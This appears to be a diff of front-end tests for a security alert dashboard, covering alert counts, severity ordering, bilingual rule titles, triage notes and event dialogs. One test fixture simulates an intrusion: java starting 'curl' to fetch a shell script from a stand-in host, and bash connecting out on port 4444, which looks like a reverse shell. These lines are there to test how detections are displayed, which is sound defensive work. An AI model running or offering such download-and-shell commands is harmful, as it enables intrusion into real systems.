@@ -1,12 +1,17 @@
 import { screen, waitFor, within } from '@testing-library/react';
 import userEvent from '@testing-library/user-event';
 import { describe, expect, it } from 'vitest';
+import { titlesIn } from '../src/features/rules/titles';
+import { levelWeight } from '../src/lib/levels';
 import { mockDb } from '../src/mocks/handlers';
+import { violations } from './axe';
 import { currentSearch, renderApp } from './render';
 import { phoneWindow, wideWindow } from './viewport';
 
 async function alertRows() {
-  const table = await screen.findByRole('table', { name: /Alerts, newest first/ });
+  const table = await screen.findByRole('table', {
+    name: /^(Alerts, (newest|most severe) first|Alertas)/,
+  });
   return within(table).getAllByRole('row').slice(1);
 }
 
@@ -15,6 +20,31 @@ function alertByTitle(title: string) {
   if (!alert) throw new Error(`no fixture alert ${title}`);
   return alert;
 }
+
+describe('how many alerts a list has (S54)', () => {
+  const total = async () => {
+    const said = await screen.findByText(/^alerts?$/, { selector: 'span' });
+    return Number(said.querySelector('strong')?.textContent.replace(',', ''));
+  };
+
+  it('is of the alerts that are listed, whatever they are narrowed by', async () => {
+    const all = renderApp({ path: '/alerts?range=30d', language: 'en' });
+    await alertRows();
+    const everything = await total();
+    all.unmount();
+
+    const some = renderApp({ path: '/alerts?range=30d&level=critical', language: 'en' });
+    const rows = await alertRows();
+    expect(await total()).toBe(rows.length);
+    expect(rows.length).toBeLessThan(everything);
+    some.unmount();
+
+    // Beside "no alerts" it used to say how many there were of the others.
+    renderApp({ path: '/alerts?range=30d&ip=198.51.100.250', language: 'en' });
+    expect(await screen.findByText('No alerts')).toBeVisible();
+    expect(await total()).toBe(0);
+  });
+});
 
 describe('alerts side panel (S50-01)', () => {
   it('opens the chosen alert beside the list, moves focus in and back, and closes on Escape', async () => {
@@ -218,6 +248,94 @@ describe('alerts list', () => {
   });
 });
 
+describe('what to look at first (S54)', () => {
+  it('puts the most severe first when it is asked to, and says it in the address', async () => {
+    const user = userEvent.setup();
+    const { router } = renderApp({ path: '/alerts?range=30d', language: 'en' });
+    await alertRows();
+    await user.selectOptions(screen.getByLabelText('Order'), 'severity');
+    expect(router.state.location.search).toContain('sort=severity');
+    await waitFor(async () => {
+      const levels = (await alertRows()).map(
+        (row) => mockDb().alerts.find(({ id }) => id === row.getAttribute('data-row-id'))?.level,
+      );
+      expect(levels).toEqual(
+        levels.toSorted((a, b) => levelWeight(b ?? 'low') - levelWeight(a ?? 'low')),
+      );
+      expect(levels[0]).toBe('critical');
+    });
+    await user.selectOptions(screen.getByLabelText('Order'), 'recent');
+    expect(router.state.location.search).not.toContain('sort');
+  });
+
+  it('says what each rule alerts of under its title, once when they are together', async () => {
+    const alert = alertByTitle('SQL Injection Strings In URI');
+    renderApp({ path: `/alerts?ruleId=${alert.ruleId}&range=30d`, language: 'en' });
+    const rows = await alertRows();
+    expect(rows.length).toBeGreaterThan(1);
+    const says = 'The rule "SQL Injection Strings In URI" matched.';
+    expect(await screen.findAllByText(says)).toHaveLength(1);
+    expect(within(rows[0] as HTMLElement).getByText(says)).toBeInTheDocument();
+  });
+
+  it('names them so where the Overview says which rules raise the most (S54)', async () => {
+    renderApp({ path: '/?range=30d', language: 'es' });
+    const panel = within(await screen.findByRole('region', { name: 'Reglas principales' }));
+    const links = await panel.findAllByRole('link');
+    const { rules } = mockDb();
+    const shown = links.map((link) => {
+      const rule = rules.find(({ id }) => link.getAttribute('href') === `/rules/${id}`);
+      return { said: link.textContent, rule };
+    });
+    for (const { said, rule } of shown) {
+      if (rule) expect(said).toBe(titlesIn('es').ofRule(rule));
+    }
+    expect(shown.some(({ said, rule }) => rule && said !== rule.title)).toBe(true);
+  });
+
+  it('names the rules of Ámbar in Spanish, and those of SigmaHQ as their author did', async () => {
+    renderApp({ path: '/alerts?range=30d', language: 'es' });
+    const own = await screen.findAllByText(
+      'Pocas contraseñas probadas en muchas cuentas por SSH, desde una dirección',
+    );
+    expect(own.length).toBeGreaterThan(0);
+    expect(screen.getAllByText('SQL Injection Strings In URI').length).toBeGreaterThan(0);
+  });
+
+  it('opens the panel with the title too, and keeps an alert in it once it is acknowledged', async () => {
+    const restore = wideWindow();
+    try {
+      const user = userEvent.setup();
+      const { router } = renderApp({ path: '/alerts?status=new&range=30d', language: 'en' });
+      const rows = await alertRows();
+      const first = mockDb().alerts.find(({ id }) => id === rows[0]?.getAttribute('data-row-id'));
+      if (!first) throw new Error('no alert');
+      await user.click(within(rows[0] as HTMLElement).getByRole('link', { name: first.ruleTitle }));
+      expect(router.state.location.pathname).toBe('/alerts');
+      const panel = await screen.findByRole('complementary', { name: first.ruleTitle });
+      expect(panel).toHaveTextContent(/^Alert 1 of/);
+      await user.click(within(panel).getByRole('button', { name: 'Acknowledge' }));
+      await waitFor(() => expect(first.status).toBe('acknowledged'));
+      // It left the list of the new ones, and whoever was reading it goes on reading it.
+      await waitFor(() => expect(panel).toHaveTextContent(/^Not in this list any more/));
+      expect(screen.getByRole('complementary', { name: first.ruleTitle })).toBe(panel);
+      expect(
+        within(panel).getByRole('link', { name: 'See the acknowledged ones' }),
+      ).toHaveAttribute('href', '/alerts?status=acknowledged');
+      expect(within(panel).queryByRole('button', { name: 'Acknowledge' })).not.toBeInTheDocument();
+      // The next one is the one that took its place.
+      const [now] = await alertRows();
+      await user.click(within(panel).getByRole('button', { name: 'Next alert' }));
+      expect(new URLSearchParams(router.state.location.search).get('alert')).toBe(
+        now?.getAttribute('data-row-id'),
+      );
+      await waitFor(() => expect(screen.getByText(/^Alert 1 of/)).toBeInTheDocument());
+    } finally {
+      restore();
+    }
+  });
+});
+
 describe('alert detail', () => {
   it('acknowledges, closes with a resolution and reopens an alert', async () => {
     const user = userEvent.setup();
@@ -236,7 +354,7 @@ describe('alert detail', () => {
     expect(triage.getByText('New')).toHaveAttribute('aria-current', 'step');
     await user.click(triage.getByRole('button', { name: 'Acknowledge' }));
     await waitFor(() => expect(alert.status).toBe('acknowledged'));
-    expect(await screen.findByText('Alert updated')).toBeInTheDocument();
+    expect(await screen.findByText(/^Acknowledged\. It is in/)).toBeInTheDocument();
     await waitFor(() =>
       expect(screen.queryByRole('button', { name: 'Acknowledge' })).not.toBeInTheDocument(),
     );
@@ -244,7 +362,7 @@ describe('alert detail', () => {
     triage = await triagePanel();
     const close = triage.getByRole('button', { name: 'Close alert' });
     expect(close).toBeDisabled();
-    await user.selectOptions(triage.getByLabelText('Resolution'), 'false_positive');
+    await user.selectOptions(triage.getByLabelText('What it is'), 'false_positive');
     await user.type(triage.getByLabelText('Note'), 'QA team test');
     await user.click(close);
     await waitFor(() => expect(alert.status).toBe('closed'));
@@ -254,6 +372,114 @@ describe('alert detail', () => {
     await user.click(await screen.findByRole('button', { name: 'Reopen alert' }));
     await waitFor(() => expect(alert.status).toBe('new'));
     expect(alert.resolution).toBeNull();
+  });
+
+  it('saves what the alert is and the note when it is acknowledged, and later with a button (S54)', async () => {
+    const user = userEvent.setup();
+    const alert = alertByTitle('Cross Site Scripting Strings');
+    renderApp({ path: `/alerts/${alert.id}`, language: 'en' });
+    const panel = async () =>
+      within(
+        (await screen.findByRole('heading', { name: 'What to do next' })).closest(
+          'section',
+        ) as HTMLElement,
+      );
+    let triage = await panel();
+    // Each answer says what it means.
+    expect(
+      triage.getByRole('option', { name: 'True positive: a real incident' }),
+    ).toBeInTheDocument();
+    await user.selectOptions(triage.getByLabelText('What it is'), 'true_positive');
+    // An attack needs a case, and not a way to stop hearing of it.
+    expect(screen.getByText('A real incident needs a case')).toBeInTheDocument();
+    expect(screen.queryByText('Is this normal here?')).not.toBeInTheDocument();
+    await user.click(triage.getByRole('button', { name: 'Acknowledge' }));
+    await waitFor(() => expect(alert.status).toBe('acknowledged'));
+    expect(alert.resolution).toBe('true_positive');
+
+    triage = await panel();
+    const save = triage.getByRole('button', { name: 'Save' });
+    expect(save).toBeDisabled();
+    await user.type(triage.getByLabelText('Note'), 'The server is isolated');
+    expect(triage.getByText('Not saved yet.')).toBeInTheDocument();
+    await user.click(save);
+    await waitFor(() => expect(alert.note).toBe('The server is isolated'));
+    expect(alert).toMatchObject({ status: 'acknowledged', resolution: 'true_positive' });
+    expect(await screen.findByText('Saved')).toBeInTheDocument();
+
+    // Closed as an attack, its case is still offered, and its note can be changed.
+    triage = await panel();
+    await user.click(triage.getByRole('button', { name: 'Close alert' }));
+    await waitFor(() => expect(alert.status).toBe('closed'));
+    expect(screen.getByText('A real incident needs a case')).toBeInTheDocument();
+    triage = await panel();
+    await user.type(triage.getByLabelText('Note'), '. Rebuilt on Monday');
+    await user.click(triage.getByRole('button', { name: 'Save' }));
+    await waitFor(() => expect(alert.note).toBe('The server is isolated. Rebuilt on Monday'));
+    expect(alert).toMatchObject({ status: 'closed', resolution: 'true_positive' });
+  });
+
+  it('says what its events did, and where an address of others is in them (S54)', async () => {
+    const db = mockDb();
+    const alert = alertByTitle('SQL Injection Strings In URI');
+    const [id] = db.alertEvents.get(alert.id) ?? [];
+    const template = db.events.find((event) => event.id === id);
+    if (!template) throw new Error('no event');
+    const connection = {
+      ...template,
+      id: '019a1b2c-3d4e-7f00-8a00-0000000001e1',
+      source: 'sysmon' as const,
+      category: 'network' as const,
+      action: 'network_connection',
+      outcome: 'success' as const,
+      user: 'inventario',
+      srcIp: '10.20.0.50',
+      message: '{}',
+      fields: {
+        'process.name': 'bash',
+        'destination.ip': '203.0.113.120',
+        'destination.port': 4444,
+      },
+    };
+    const download = {
+      ...connection,
+      id: '019a1b2c-3d4e-7f00-8a00-0000000001e2',
+      category: 'process' as const,
+      action: 'process_start',
+      fields: {
+        'process.name': 'curl',
+        'process.parent.name': 'java',
+        CommandLine: 'curl http://198.51.100.9/k.sh',
+      },
+    };
+    db.events.push(download, connection);
+    db.alertEvents.set(alert.id, [download.id, connection.id]);
+    alert.entities = {
+      ips: ['203.0.113.120', '198.51.100.9', '10.20.0.50'],
+      users: ['inventario'],
+      hosts: [],
+    };
+    renderApp({ path: `/alerts/${alert.id}`, language: 'en' });
+    const happened = within(
+      (await screen.findByRole('heading', { name: 'What happened' })).closest(
+        'section',
+      ) as HTMLElement,
+    );
+    expect(
+      happened.getByText(
+        'java started curl as inventario. bash connected to 203.0.113.120, port 4444, as inventario.',
+      ),
+    ).toBeInTheDocument();
+    const line = (name: string) => happened.getByRole('link', { name }).closest('li');
+    expect(line('203.0.113.120')).toHaveTextContent('the host connected to it, port 4444');
+    expect(line('198.51.100.9')).toHaveTextContent('it is in a command');
+    expect(line('10.20.0.50')).not.toHaveTextContent(/connected|command/);
+  });
+
+  it('offers to look for an address in the events when no alert names it (S54)', async () => {
+    renderApp({ path: '/alerts?ip=203.0.113.250', language: 'en' });
+    const link = await screen.findByRole('link', { name: 'Look for 203.0.113.250 in the events' });
+    expect(link).toHaveAttribute('href', '/events?q=203.0.113.250&range=7d');
   });
 
   it('shows the DRL 1.1 attribution of a SigmaHQ rule: author, rule link and license', async () => {
@@ -311,6 +537,35 @@ describe('alert detail', () => {
     expect(screen.getByRole('heading', { name: 'Playbook' })).toBeInTheDocument();
   });
 
+  it('opens an event over the alert, which is there when it closes (S54)', async () => {
+    const user = userEvent.setup();
+    const alert = alertByTitle('SQL Injection Strings In URI');
+    const { router } = renderApp({ path: `/alerts/${alert.id}`, language: 'es' });
+    const timeline = (
+      await screen.findByRole('heading', { name: 'Eventos que la dispararon' })
+    ).closest('section') as HTMLElement;
+    const [link] = within(timeline).getAllByRole('link', { name: 'Abrir evento' });
+    await user.click(link as HTMLElement);
+    const dialog = await screen.findByRole('dialog', { name: 'Detalle del evento' });
+    const id = new URLSearchParams(router.state.location.search).get('event');
+    const event = mockDb().events.find((one) => one.id === id);
+    // It begins with the line that the page cut, and there is no search to narrow.
+    const [says] = await within(dialog).findAllByLabelText('Qué dice');
+    expect(says).toHaveTextContent(String(event?.fields['url.original']).slice(0, 40));
+    expect(within(dialog).queryByRole('button', { name: /^Quedarte con/ })).toBeNull();
+    expect(
+      within(dialog).getByRole('link', {
+        name: 'Verlo en Eventos, donde se busca por cualquiera de sus valores',
+      }),
+    ).toHaveAttribute('href', `/events?event=${id}`);
+    expect(await violations()).toEqual([]);
+
+    await user.keyboard('{Escape}');
+    await waitFor(() => expect(screen.queryByRole('dialog')).toBeNull());
+    expect(router.state.location.pathname).toBe(`/alerts/${alert.id}`);
+    expect(router.state.location.search).toBe('');
+  });
+
   it('puts "Acknowledge" at the top right too, as the same action with the typed note', async () => {
     const user = userEvent.setup();
     const alert = alertByTitle('Cross Site Scripting Strings');
@@ -332,7 +587,7 @@ describe('alert detail', () => {
   it('reads from what happened to the rule, with the controls after the evidence', async () => {
     const alert = alertByTitle('SQL Injection Strings In URI');
     renderApp({ path: `/alerts/${alert.id}`, language: 'en' });
-    await screen.findByRole('heading', { name: 'Triage steps' });
+    await screen.findByRole('heading', { name: 'To find out what happened' });
     // The order of the page is the order on a phone and for a screen reader; from 1280 px
     // the controls and the host are drawn beside the rest (S50b-05).
     const page = within(screen.getByRole('main'));
